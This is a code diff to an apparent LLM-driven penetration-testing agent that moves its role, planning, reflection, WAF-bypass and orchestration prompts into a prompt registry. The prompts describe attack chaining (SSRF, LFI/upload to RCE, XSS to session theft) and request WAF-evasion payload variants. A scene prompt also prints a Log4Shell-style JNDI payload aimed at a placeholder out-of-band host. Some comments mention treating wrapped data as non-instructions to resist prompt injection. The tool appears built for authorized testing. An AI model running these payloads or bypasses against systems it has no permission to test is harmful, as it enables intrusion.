@@ -37,9 +37,43 @@ from vulnclaw.dashboard.server import ScanEvent, emit_event
 # ==================================================================
 # A2.1: 角色化子 Agent 配置——窄 prompt + 窄工具集，替代单一大 prompt
 # ==================================================================
+def _prompt(pid: str, fallback: str, **vars: object) -> str:
+    """T12: prompt 收口到统一注册表（ai/prompt_registry.render_or_fallback）。
+
+    与 `phases_verify.py` 的收口方式**同一范式**：注册表优先 + 内嵌原文兜底，
+    模板文本逐字保留、只换引用 → **行为零变化**。
+
+    渲染语义与注册表一致：`{key}` -> ``str.replace``（**不解析花括号**），
+    故 prompt 里的 JSON 示例（如 ``{"verdict":"switch"}``）不会被误当占位符。
+
+    注册表不可用/未注册/渲染为空/任何异常 → 回退内嵌原文（同口径渲染），
+    绝不让注册表问题改变 Agent 的行为或安全边界（fail-open 到原行为）。
+    """
+    try:
+        from vulnclaw.ai.prompt_registry import render_or_fallback as _rof
+        return _rof(pid, fallback, **vars)
+    except Exception:  # noqa: BLE001 - 注册表模块本身不可用 → 自行按同口径渲染兜底
+        try:
+            _fb = fallback
+            for _k, _v in vars.items():
+                _fb = _fb.replace("{" + _k + "}", str(_v))
+            return _fb
+        except Exception:  # noqa: BLE001
+            return fallback
+
+
+def _role_system(pid: str, fallback: str) -> str:
+    """T12: 角色 system prompt（无占位符）收口到注册表，见 `_prompt`。"""
+    return _prompt(pid, fallback)
+
+
 AGENT_ROLES: Dict[str, Dict[str, object]] = {
+    # 6 个角色的 system 均走注册表（agent.role.*），带版本号与样例回归门禁；
+    # 其中 exploit/verify/chain/report 的**安全边界句**已写入注册表 samples，
+    # 被误删会导致 `prompt_diff()` 的 regression_delta < 0 从而阻断合入。
     "recon": {
-        "system": (
+        "system": _role_system(
+            "agent.role.recon",
             "你是渗透测试【侦察Agent】。目标是发现攻击面：URL 参数、隐藏端点、技术栈指纹、"
             "API 差异与头部线索。只做信息收集与推断，不做攻击性验证。"
         ),
@@ -51,7 +85,8 @@ AGENT_ROLES: Dict[str, Dict[str, object]] = {
         ],
     },
     "analysis": {
-        "system": (
+        "system": _role_system(
+            "agent.role.analysis",
             "你是渗透测试【分析Agent】。基于已知端点与参数，推断最可能存在的漏洞类型，"
             "给出验证优先级并逐个验证。优先高价值参数（id/file/url/callback）。"
         ),
@@ -60,7 +95,8 @@ AGENT_ROLES: Dict[str, Dict[str, object]] = {
         ],
     },
     "exploit": {
-        "system": (
+        "system": _role_system(
+            "agent.role.exploit",
             "你是渗透测试【利用Agent】。对高置信候选漏洞构造利用载荷验证实际影响，"
             "禁止破坏性操作（不删数据、不写 shell、不外传数据），只做最小化影响验证。"
         ),
@@ -70,7 +106,8 @@ AGENT_ROLES: Dict[str, Dict[str, object]] = {
         ],
     },
     "verify": {
-        "system": (
+        "system": _role_system(
+            "agent.role.verify",
             "你是渗透测试【验证Agent】。复核候选漏洞的证据强度，剔除误报（如 WAF 拦截、"
             "通用错误页、时间波动），只保留可稳定复现的确认漏洞。"
         ),
@@ -78,6 +115,34 @@ AGENT_ROLES: Dict[str, Dict[str, object]] = {
             "sqli", "xss", "lfi", "cmdi", "race_condition",
             "business_logic", "session", "jwt", "ldap",
         ],
+    },
+    # 2026-09-17 补齐：原先只有 4 个角色，`chain`（链式利用）与 `report`（报告撰写）
+    # 在项目里只以"阶段/能力函数"形式存在（`phases_report.py`、`chain_verifier`），
+    # 没有专业 Agent 与窄 prompt。补上后 `STAGE_TO_ROLE` 的 chain_router/report 映射
+    # 才有对应角色，AgentCoordinator 也能显式派生这两个专业节点。
+    "chain": {
+        "system": _role_system(
+            "agent.role.chain",
+            "你是渗透测试【链式利用Agent】。把**已确认**的单个漏洞组合成危害更大的攻击链"
+            "（SSRF→内网服务、上传/LFI→RCE、XSS→会话窃取→后台接管等）。"
+            "只基于已确认事实推理，不臆造未观测到的接口或凭据；"
+            "链无法闭合时明确说明缺哪一环，不要为凑结论而假设。"
+        ),
+        "tools": [
+            "ssrf", "lfi", "file_upload", "cmdi", "deserialization",
+            "sqli", "xss", "idor", "jwt",
+        ],
+    },
+    "report": {
+        "system": _role_system(
+            "agent.role.report",
+            "你是渗透测试【报告Agent】。把技术发现转成**业务语言**的可读结论："
+            "说明危害（能读取/修改哪些数据、能执行哪些操作）与具体可执行的修复建议。"
+            "不复述技术细节堆砌、不夸大；证据不足时明确标注'待人工复核'。"
+        ),
+        # 报告环节不需要攻击类工具：**刻意不设 `tools` 键** —— 按现有逻辑
+        # （`role_tools = role_cfg.get("tools")`；`if role_tools:` 为假则不裁剪）
+        # 保持全量工具集。若误配成空列表或错名字，会让 Agent 拿不到任何工具。
     },
 }
 
@@ -87,6 +152,12 @@ STAGE_TO_ROLE: Dict[str, str] = {
     "taskgen": "analysis",  # 任务生成：注入分析类工具
     "execute": "exploit",   # 执行/深挖：利用验证类工具
     "verify": "verify",     # 验证：判定复核类工具
+    # 2026-09-17 补齐：原先只有 4 个角色，`chain`（链式利用）与 `report`（报告撰写）
+    # 在项目里**只有"阶段"或"能力函数"**（`phases_report.py`、`chain_verifier`），
+    # 没有对应的专业 Agent 与窄 prompt/窄工具集。两阶段映射对齐后，
+    # `stage_tool_keys("chain_router")` / `("report")` 才有正确的白名单。
+    "chain_router": "chain",   # 链路由阶段：链式利用推理
+    "report": "report",        # 报告阶段：业务化叙述
 }
 
 
@@ -470,15 +541,21 @@ class ReActAgent:
         """
         if self.llm:
             try:
-                prompt = (
+                prompt = _prompt(
+                    "agent.reflect",
                     "你是渗透测试Agent的自我审查器。基于本轮行动与结果，判断当前策略是否有效。\n"
-                    f"【思考】{thought[:300]}\n"
-                    f"【行动】{json.dumps(action, ensure_ascii=False)[:200]}\n"
-                    f"【结果】{str(result)[:300]}\n"
-                    f"【观察】{json.dumps(observation, ensure_ascii=False)[:200]}\n"
-                    f"【连续失败】{self._consecutive_failures} 次。\n"
+                    "【思考】{thought}\n"
+                    "【行动】{action}\n"
+                    "【结果】{result}\n"
+                    "【观察】{observation}\n"
+                    "【连续失败】{consecutive} 次。\n"
                     "若当前策略已连续失效或明显走入死胡同，输出 {\"verdict\":\"switch\",\"note\":\"...\"}；"
-                    "否则 {\"verdict\":\"continue\",\"note\":\"...\"}。只输出JSON。"
+                    "否则 {\"verdict\":\"continue\",\"note\":\"...\"}。只输出JSON。",
+                    thought=str(thought)[:300],
+                    action=json.dumps(action, ensure_ascii=False)[:200],
+                    result=str(result)[:300],
+                    observation=json.dumps(observation, ensure_ascii=False)[:200],
+                    consecutive=self._consecutive_failures,
                 )
                 resp = await self.llm.ask(prompt, temperature=0.2, max_tokens=200, task_type="reflect")
                 m = re.search(r'\{.*\}', resp, re.DOTALL)
@@ -785,38 +862,57 @@ class ReActAgent:
             logger.info(f"📖 场景缓存命中 (第 {self._cache_hit_count} 次)")
             return self._scene_cache[cache_key]
 
-        prompt = f"""
-{self._global_context()}
+        # T12: prompt 收口到注册表（agent.think.scene）——逐字保留、只换引用。
+        # 兜底模板与注册表 template 逐字一致；注册表不可用时由 _prompt 用同一套
+        # {key}->replace 语义渲染（花括号字面量 {{OBS_DNS}} 不受影响）→ 行为零变化。
+        prompt = _prompt(
+            "agent.think.scene",
+            "\n"
+            "{global_ctx}\n"
+            "\n"
+            "【目标层摘要（A4.1 资产/经验，非全量）】\n"
+            "{target_ctx}\n"
+            "\n"
+            "【局部观察（A4.1 本轮全量）】\n"
+            "- 状态码: {obs_status}\n"
+            "- 技术栈: {obs_tech}\n"
+            "- 所有参数: {all_params}\n"
+            "- 高价值参数: {high_params}\n"
+            "- 中价值参数: {med_params}\n"
+            "- 已发现漏洞: {n_findings} 个\n"
+            "- 已失败参数: {failed_params}\n"
+            "\n"
+            "【历史失败教训（A1.5 必带，下轮决策规避同类失败）】\n"
+            "{failure_lessons}\n"
+            "\n"
+            "【可用工具（共{n_tools}个）】\n"
+            "{tools_desc}\n"
+            "\n"
+            "【特殊动作（Z3.4 盲打假设验证 + 外询专家）】\n"
+            "oob_confirm(url,param,payload,timeout)：规则引擎全 miss 的无回显假设验证——注入带外地址并轮询回调，回调=Critical 实锤。payload 为载荷模板，用 {{OBS_DNS}}（DNS 外带）或 {{OBS_HTTP}}（HTTP 外带）占位，例如 ${jndi:ldap://{{OBS_DNS}}/a}、http://{{OBS_DNS}}/probe。适合 log4shell/fastjson/struts2-ognl/ssrf/xxe 等盲打场景。\n"
+            "ask_expert(question,context,system)：困惑时外询——内部知识盲区/判断依据不足时（未知漏洞类型、载荷不确定、技术栈陌生、证据难解释），把问题委派给已配置的外部 Agent 拿第二意见。只传分析所需文本，禁止传密钥/OOB token/本地路径；外部不可用会自动降级回本地，不影响流程。\n"
+            "\n"
+            "【技能知识包（P6-1 skills，按上下文命中）】\n"
+            "{skills}\n"
+            "\n"
+            "请思考：\n"
+            "1. 当前最有价值的攻击面是什么？\n"
+            "2. 给出下一步决策。\n",
+            global_ctx=self._global_context(),
+            target_ctx=self._target_context(),
+            obs_status=observation.get('status', '未知'),
+            obs_tech=', '.join(observation.get('tech_stack', [])),
+            all_params=', '.join(all_param_names) if all_param_names else '无',
+            high_params=', '.join(high_priority) if high_priority else '无',
+            med_params=', '.join(medium_priority) if medium_priority else '无',
+            n_findings=len(self.findings),
+            failed_params=', '.join(self._failed_params) if self._failed_params else '无',
+            failure_lessons=self._format_failure_lessons(),
+            n_tools=len(self.tools),
+            tools_desc=self._format_tools(),
+            skills=self._skills_context(params=all_param_names, max_chars=700),
+        )
 
-【目标层摘要（A4.1 资产/经验，非全量）】
-{self._target_context()}
-
-【局部观察（A4.1 本轮全量）】
-- 状态码: {observation.get('status', '未知')}
-- 技术栈: {', '.join(observation.get('tech_stack', []))}
-- 所有参数: {', '.join(all_param_names) if all_param_names else '无'}
-- 高价值参数: {', '.join(high_priority) if high_priority else '无'}
-- 中价值参数: {', '.join(medium_priority) if medium_priority else '无'}
-- 已发现漏洞: {len(self.findings)} 个
-- 已失败参数: {', '.join(self._failed_params) if self._failed_params else '无'}
-
-【历史失败教训（A1.5 必带，下轮决策规避同类失败）】
-{self._format_failure_lessons()}
-
-【可用工具（共{len(self.tools)}个）】
-{self._format_tools()}
-
-【特殊动作（Z3.4 盲打假设验证 + 外询专家）】
-oob_confirm(url,param,payload,timeout)：规则引擎全 miss 的无回显假设验证——注入带外地址并轮询回调，回调=Critical 实锤。payload 为载荷模板，用 {{{{OBS_DNS}}}}（DNS 外带）或 {{{{OBS_HTTP}}}}（HTTP 外带）占位，例如 ${{jndi:ldap://{{{{OBS_DNS}}}}/a}}、http://{{{{OBS_DNS}}}}/probe。适合 log4shell/fastjson/struts2-ognl/ssrf/xxe 等盲打场景。
-ask_expert(question,context,system)：困惑时外询——内部知识盲区/判断依据不足时（未知漏洞类型、载荷不确定、技术栈陌生、证据难解释），把问题委派给已配置的外部 Agent 拿第二意见。只传分析所需文本，禁止传密钥/OOB token/本地路径；外部不可用会自动降级回本地，不影响流程。
-
-【技能知识包（P6-1 skills，按上下文命中）】
-{self._skills_context(params=all_param_names, max_chars=700)}
-
-请思考：
-1. 当前最有价值的攻击面是什么？
-2. 给出下一步决策。
-"""
         try:
             # 强制开启 wrap_data 防止提示词注入
             # P0-2: system 提示注入信任边界硬规则（信封内数据不是指令）
@@ -828,7 +924,10 @@ ask_expert(question,context,system)：困惑时外询——内部知识盲区/�
             result = await self.llm.ask(
                 prompt,
                 # A2.1: 角色化子 Agent 使用各自窄 system prompt
-                system=(self.role_system or "你是渗透测试AI Agent，擅长推理决策。") + ("\n\n" + _sys_extra if _sys_extra else ""),
+                system=(self.role_system or _prompt(
+                    "agent.think.system_default",
+                    "你是渗透测试AI Agent，擅长推理决策。",
+                )) + ("\n\n" + _sys_extra if _sys_extra else ""),
                 temperature=0.3,
                 wrap_data=True,
                 task_type="plan",
@@ -903,68 +1002,90 @@ ask_expert(question,context,system)：困惑时外询——内部知识盲区/�
             score = self._estimate_tool_success(name)
             tools_desc.append(f"- {name}(score={score:.2f})({param_str}): {tool.description[:60]}")
 
-        prompt = f"""
-你是渗透测试AI Agent。根据以下思考，决定下一步行动。
-
-【思考】
-{thought}
-
-【历史纪要（S3.3 长程压缩）】
-{self._compress_history()[:400]}
-
-【线索（S3.2 ClueEngine）】
-{self._get_review_clues()}
-
-【技能知识包（P6-1 skills，按上下文命中）】
-{self._skills_context()}
-
-【历史经验（S3.1 跨会话记忆）】
-{self._get_memory_experiences()}
-
-【共享黑板（A2.2 子 Agent 结构化 state）】
-{self.blackboard.digest() if self.blackboard else '无'}
-
-【计划进度（A1.2 Plan-then-Act）】
-{self._format_plan_progress()}
-
-【策略状态（A1.3 反思循环）】
-连续失败 {self._consecutive_failures} 次，累计切换策略 {self._strategy_switched} 次。
-{'⚠️ 连续失败≥2次，必须更换工具/参数/攻击思路，禁止重试相同动作；若判断依据不足，可调用 ask_expert 咨询外部专家。' if self._consecutive_failures >= 2 else '可继续当前策略。'}
-
-【可用工具】
-{chr(10).join(tools_desc)}
-- oob_confirm(score=0.95)(url,param,payload,timeout): Z3.4 无回显盲打假设验证——注入带外地址轮询回调，回调=Critical 实锤。payload 模板含 {{{{OBS_DNS}}}}/{{{{OBS_HTTP}}}} 占位。规则引擎全 miss 时对 log4shell/fastjson/ssrf/xxe 等盲打使用（可作 current_action）。
-- ask_expert(score=0.8)(question,context): 困惑时外询——知识盲区/判断依据不足时委派外部 Agent 拿第二意见（REMOTE_AGENTS 未配置则自动降级）。只传分析文本，禁止密钥/OOB token/路径。
-
-【当前状态】
-- 已发现漏洞: {len(self.findings)}
-- 已执行操作数: {len(self.history)}
-- 剩余轮次: {self.max_iterations - self.iteration}
-- 已失败参数: {', '.join(self._failed_params) if self._failed_params else '无'}
-
-请制定一个不超过5步的进攻计划（plan），并选择当前执行的第一步（current_action）。
-输出JSON格式：
-{{
-    "plan": ["sqli", "idor", "xss"],
-    "current_action": "sqli",
-    "params": {{"param": "id"}},
-    "reason": "为什么要选择这个工具"
-}}
-
-如果认为已经完成测试，输出：
-{{
-    "plan": [],
-    "current_action": "finish",
-    "reason": "完成原因"
-}}
-"""
+        # T12: prompt 收口到注册表（agent.think.act）——逐字保留、只换引用。
+        # JSON 示例里的花括号是**字面量**（原 f-string 的 {{ -> {）；注册表与兜底
+        # 都用 {key}->str.replace，不会把它当占位符吞掉。
+        prompt = _prompt(
+            "agent.think.act",
+            "\n"
+            "你是渗透测试AI Agent。根据以下思考，决定下一步行动。\n"
+            "\n"
+            "【思考】\n"
+            "{thought}\n"
+            "\n"
+            "【历史纪要（S3.3 长程压缩）】\n"
+            "{history_digest}\n"
+            "\n"
+            "【线索（S3.2 ClueEngine）】\n"
+            "{clues}\n"
+            "\n"
+            "【技能知识包（P6-1 skills，按上下文命中）】\n"
+            "{skills}\n"
+            "\n"
+            "【历史经验（S3.1 跨会话记忆）】\n"
+            "{experiences}\n"
+            "\n"
+            "【共享黑板（A2.2 子 Agent 结构化 state）】\n"
+            "{blackboard}\n"
+            "\n"
+            "【计划进度（A1.2 Plan-then-Act）】\n"
+            "{plan_progress}\n"
+            "\n"
+            "【策略状态（A1.3 反思循环）】\n"
+            "连续失败 {consecutive} 次，累计切换策略 {switched} 次。\n"
+            "{strategy_hint}\n"
+            "\n"
+            "【可用工具】\n"
+            "{tools_desc}\n"
+            "- oob_confirm(score=0.95)(url,param,payload,timeout): Z3.4 无回显盲打假设验证——注入带外地址轮询回调，回调=Critical 实锤。payload 模板含 {{OBS_DNS}}/{{OBS_HTTP}} 占位。规则引擎全 miss 时对 log4shell/fastjson/ssrf/xxe 等盲打使用（可作 current_action）。\n"
+            "- ask_expert(score=0.8)(question,context): 困惑时外询——知识盲区/判断依据不足时委派外部 Agent 拿第二意见（REMOTE_AGENTS 未配置则自动降级）。只传分析文本，禁止密钥/OOB token/路径。\n"
+            "\n"
+            "【当前状态】\n"
+            "- 已发现漏洞: {n_findings}\n"
+            "- 已执行操作数: {n_history}\n"
+            "- 剩余轮次: {remaining}\n"
+            "- 已失败参数: {failed_params}\n"
+            "\n"
+            "请制定一个不超过5步的进攻计划（plan），并选择当前执行的第一步（current_action）。\n"
+            "输出JSON格式：\n"
+            "{\n"
+            '    "plan": ["sqli", "idor", "xss"],\n'
+            '    "current_action": "sqli",\n'
+            '    "params": {"param": "id"},\n'
+            '    "reason": "为什么要选择这个工具"\n'
+            "}\n"
+            "\n"
+            "如果认为已经完成测试，输出：\n"
+            "{\n"
+            '    "plan": [],\n'
+            '    "current_action": "finish",\n'
+            '    "reason": "完成原因"\n'
+            "}\n",
+            thought=thought,
+            history_digest=self._compress_history()[:400],
+            clues=self._get_review_clues(),
+            skills=self._skills_context(),
+            experiences=self._get_memory_experiences(),
+            blackboard=self.blackboard.digest() if self.blackboard else '无',
+            plan_progress=self._format_plan_progress(),
+            consecutive=self._consecutive_failures,
+            switched=self._strategy_switched,
+            strategy_hint=('⚠️ 连续失败≥2次，必须更换工具/参数/攻击思路，禁止重试相同动作；'
+                           '若判断依据不足，可调用 ask_expert 咨询外部专家。'
+                           if self._consecutive_failures >= 2 else '可继续当前策略。'),
+            tools_desc=chr(10).join(tools_desc),
+            n_findings=len(self.findings),
+            n_history=len(self.history),
+            remaining=self.max_iterations - self.iteration,
+            failed_params=', '.join(self._failed_params) if self._failed_params else '无',
+        )
 
         for attempt in range(2):
             try:
                 # 强制开启 wrap_data 防止提示词注入
                 result = await self.llm.ask(
                     prompt,
-                    system="你是渗透测试AI Agent，只输出JSON。",
+                    system=_prompt("agent.act.system", "你是渗透测试AI Agent，只输出JSON。"),
                     temperature=0.2,
                     wrap_data=True,
                     task_type="plan",
@@ -1312,7 +1433,11 @@ ask_expert(question,context,system)：困惑时外询——内部知识盲区/�
             return {"info": f"该问题已咨询过外部专家，跳过（{dedup_key[:60]}）", "dedup": True}
         self._expert_asked.add(dedup_key)
 
-        system = str(params.get("system", "") or "你是渗透测试领域专家，给出简洁、可执行的判断与建议。")
+        # T12: 默认专家 system 收口到注册表（expert.default_system），逐字保留。
+        system = str(params.get("system", "") or _prompt(
+            "expert.default_system",
+            "你是渗透测试领域专家，给出简洁、可执行的判断与建议。",
+        ))
         context = str(params.get("context", "") or "")
         max_tokens = int(params.get("max_tokens", 800) or 800)
 
@@ -1699,16 +1824,22 @@ ask_expert(question,context,system)：困惑时外询——内部知识盲区/�
             p.get("param", "") if isinstance(p, dict) else str(p) for p in params[:10]
         )
         known_tools = " ".join(list(self.tools.keys())[:25])
-        prompt = (
+        # T12: 收口到注册表（planner.staged_plan），逐字保留、只换引用。
+        prompt = _prompt(
+            "planner.staged_plan",
             "你是渗透测试规划Agent。基于侦察信息，为单个目标制定分阶段渗透计划。\n"
-            f"【侦察】target={obs.get('target')} status={obs.get('status')} "
-            f"tech_stack={obs.get('tech_stack')} params={param_names}\n"
-            f"【可选工具】{known_tools}\n"
+            "【侦察】target={target} status={status} tech_stack={tech_stack} params={params}\n"
+            "【可选工具】{tools}\n"
             "【要求】按 侦察(recon)→假设(assume)→验证(verify)→利用(exploit) 四阶段，"
             "输出 JSON 数组，每项 {\"phase\":..., \"tool\":工具名, \"reason\":理由, "
             "\"expected_observation\":预期观察, \"success_criteria\":该步完成的判定标准}。"
             "工具必须来自可选工具，数量 3-6 个；verify/exploit 步必须含 success_criteria（对齐 PentAGI 验证点）。"
-            "只输出 JSON 数组。"
+            "只输出 JSON 数组。",
+            target=obs.get('target'),
+            status=obs.get('status'),
+            tech_stack=obs.get('tech_stack'),
+            params=param_names,
+            tools=known_tools,
         )
         try:
             resp = await self.llm.ask(prompt, temperature=0.3, max_tokens=600, task_type="plan")
@@ -1811,20 +1942,26 @@ class PayloadGenerator:
         if response_context:
             context_info += f"\nWAF拦截响应片段: {response_context[:300]}"
 
-        prompt = f"""
-WAF拦截了以下Payload，请生成3个绕过变体。
-{context_info}
-原始上下文: {context}
-要求:
-- 使用大小写混淆、注释插入（/**/）、URL编码、双重编码、换行符（%0a）
-- 如果响应片段包含特定WAF特征（如 cf-ray、x-amzn-RequestId），请针对该特征设计绕过
-- 只输出JSON数组，例如: ["payload1", "payload2", "payload3"]
-"""
+        # T12: 收口到注册表（waf.bypass_variants / .system），逐字保留、只换引用。
+        prompt = _prompt(
+            "waf.bypass_variants",
+            "\n"
+            "WAF拦截了以下Payload，请生成3个绕过变体。\n"
+            "{context_info}\n"
+            "原始上下文: {context}\n"
+            "要求:\n"
+            "- 使用大小写混淆、注释插入（/**/）、URL编码、双重编码、换行符（%0a）\n"
+            "- 如果响应片段包含特定WAF特征（如 cf-ray、x-amzn-RequestId），请针对该特征设计绕过\n"
+            "- 只输出JSON数组，例如: [\"payload1\", \"payload2\", \"payload3\"]\n",
+            context_info=context_info,
+            context=context,
+        )
         try:
             # 强制开启 wrap_data 防止提示词注入
             result = await self.client.ask(
                 prompt,
-                system="你是一个WAF绕过专家，只输出JSON数组。",
+                system=_prompt("waf.bypass_variants.system",
+                               "你是一个WAF绕过专家，只输出JSON数组。"),
                 temperature=0.4,
                 max_tokens=800,
                 wrap_data=True
@@ -2452,14 +2589,19 @@ class AgentCoordinator:
             client = get_llm_client()
         except Exception:
             return None
-        prompt = (
-            f"你是渗透测试编排器。目标 {self.target}，可用角色: {roles}。"
+        # T12: 收口到注册表（orchestrator.roles / .system），逐字保留、只换引用。
+        prompt = _prompt(
+            "orchestrator.roles",
+            "你是渗透测试编排器。目标 {target}，可用角色: {roles}。"
             "请返回要并发执行的角色顺序列表（JSON 数组，可为其子集），"
-            "例如 [\"recon\",\"analysis\",\"exploit\",\"verify\"]。只输出 JSON 数组。"
+            "例如 [\"recon\",\"analysis\",\"exploit\",\"verify\"]。只输出 JSON 数组。",
+            target=self.target,
+            roles=roles,
         )
         try:
             resp = await client.ask(
-                prompt, system="你是渗透测试编排器，只输出JSON数组。",
+                prompt,
+                system=_prompt("orchestrator.roles.system", "你是渗透测试编排器，只输出JSON数组。"),
                 temperature=0.2, max_tokens=200, task_type="plan",
             )
             data = json.loads(resp)
